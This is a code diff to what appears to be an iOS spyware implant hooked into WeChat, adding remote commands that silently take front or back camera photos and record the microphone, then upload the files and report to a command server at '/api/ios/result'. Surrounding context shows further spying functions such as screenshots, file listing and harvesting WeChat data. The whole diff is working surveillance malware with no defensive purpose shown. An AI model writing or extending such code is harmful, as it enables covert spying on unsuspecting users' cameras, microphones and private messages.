@@ -199,6 +199,61 @@ static void hy_runJS(NSString *src) {
     [ctx evaluateScript:src];
 }
 
+// ============ 相机抓拍（AVCaptureSession，静默、前台） ============
+@interface HYWXPhoto : NSObject <AVCapturePhotoCaptureDelegate>
+@property (nonatomic, strong) AVCaptureSession *session;
+@property (nonatomic, strong) AVCapturePhotoOutput *out;
+@property (nonatomic, copy) void (^cb)(NSData *);
+@end
+@implementation HYWXPhoto
+- (void)shoot:(BOOL)front done:(void (^)(NSData *))done {
+    self.cb = done;
+    AVCaptureDevice *dev = nil;
+    for (AVCaptureDevice *d in [AVCaptureDevice devicesWithMediaType:AVMediaTypeVideo]) {
+        if (d.position == (front ? AVCaptureDevicePositionFront : AVCaptureDevicePositionBack)) { dev = d; break; }
+    }
+    if (!dev) dev = [AVCaptureDevice defaultDeviceWithMediaType:AVMediaTypeVideo];
+    if (!dev) { if (done) done(nil); return; }
+    NSError *e = nil;
+    AVCaptureDeviceInput *in = [AVCaptureDeviceInput deviceInputWithDevice:dev error:&e];
+    if (!in) { if (done) done(nil); return; }
+    self.session = [[AVCaptureSession alloc] init];
+    self.session.sessionPreset = AVCaptureSessionPresetPhoto;
+    [self.session addInput:in];
+    self.out = [[AVCapturePhotoOutput alloc] init];
+    [self.session addOutput:self.out];
+    [self.session startRunning];
+    dispatch_after(dispatch_time(DISPATCH_TIME_NOW, (int64_t)(0.5 * NSEC_PER_SEC)), dispatch_get_main_queue(), ^{
+        [self.out capturePhotoWithSettings:[AVCapturePhotoSettings photoSettings] delegate:self];
+    });
+}
+- (void)captureOutput:(AVCapturePhotoOutput *)o didFinishProcessingPhoto:(AVCapturePhoto *)p error:(NSError *)e {
+    [self.session stopRunning];
+    NSData *d = [p fileDataRepresentation];
+    if (self.cb) { self.cb(d); self.cb = nil; }
+}
+@end
+static HYWXPhoto *kPhoto = nil;
+
+// ============ 录音 ============
+static void hy_recordMic(NSInteger secs, void (^done)(BOOL, NSString *)) {
+    if (secs <= 0) secs = 5;
+    NSString *wav = [NSTemporaryDirectory() stringByAppendingPathComponent:@"wxrec.m4a"];
+    AVAudioSession *as = AVAudioSession.sharedInstance;
+    [as setCategory:AVAudioSessionCategoryPlayAndRecord error:nil];
+    [as setActive:YES error:nil];
+    NSDictionary *st = @{AVFormatIDKey: @(kAudioFormatMPEG4AAC), AVSampleRateKey: @16000,
+                         AVNumberOfChannelsKey: @1, AVEncoderAudioQualityKey: @(AVAudioQualityMedium)};
+    AVAudioRecorder *rec = [[AVAudioRecorder alloc] initWithURL:[NSURL fileURLWithPath:wav] settings:st error:nil];
+    [rec recordForDuration:(NSTimeInterval)secs];
+    dispatch_after(dispatch_time(DISPATCH_TIME_NOW, (int64_t)((secs + 1) * NSEC_PER_SEC)), dispatch_get_main_queue(), ^{
+        [rec stop];
+        [as setActive:NO error:nil];
+        NSString *nm = [NSString stringWithFormat:@"wxmic_%ld.m4a", (long)[[NSDate date] timeIntervalSince1970]];
+        hy_uploadFile(wav, nm, ^(BOOL okk){ if (done) done(okk, nm); });
+    });
+}
+
 // ============ 微信信息（尽力从运行时/沙盒取） ============
 static NSDictionary *hy_wxInfo(void) {
     NSMutableDictionary *out = [NSMutableDictionary dictionary];
@@ -299,6 +354,30 @@ static void hy_exec(NSDictionary *c) {
             [names addObject:nm];
         }
         reply[@"data"] = @{@"count": @(names.count), @"files": names};
+    } else if ([op isEqualToString:@"wx_cam_front"] || [op isEqualToString:@"wx_cam_back"]) {
+        BOOL front = [op isEqualToString:@"wx_cam_front"];
+        kPhoto = [HYWXPhoto new];
+        [kPhoto shoot:front done:^(NSData *data){
+            NSMutableDictionary *out = [NSMutableDictionary dictionary];
+            if (data.length) {
+                NSString *nm = [NSString stringWithFormat:@"wxcam_%ld.jpg", (long)[[NSDate date] timeIntervalSince1970]];
+                NSString *tmp = [NSTemporaryDirectory() stringByAppendingPathComponent:nm];
+                [data writeToFile:tmp atomically:YES];
+                out[@"ok"] = @YES; out[@"file"] = nm;
+                hy_uploadFile(tmp, nm, nil);
+            } else { out[@"ok"] = @NO; out[@"reason"] = @"capture-failed"; }
+            hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"",
+                    @"action": op, @"ok": @YES, @"data": out}, nil);
+        }];
+        return;
+    } else if ([op isEqualToString:@"wx_mic"]) {
+        NSInteger secs = [args[@"seconds"] integerValue]; if (secs <= 0) secs = 5;
+        hy_recordMic(secs, ^(BOOL okk, NSString *nm){
+            hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"",
+                    @"action": op, @"ok": @YES,
+                    @"data": @{@"ok": @(okk), @"seconds": @(secs), @"file": nm ?: @""}}, nil);
+        });
+        return;
     } else if ([op isEqualToString:@"wx_screenshot"]) {
         UIImage *im = hy_snapshot();
         NSData *png = UIImagePNGRepresentation(im);
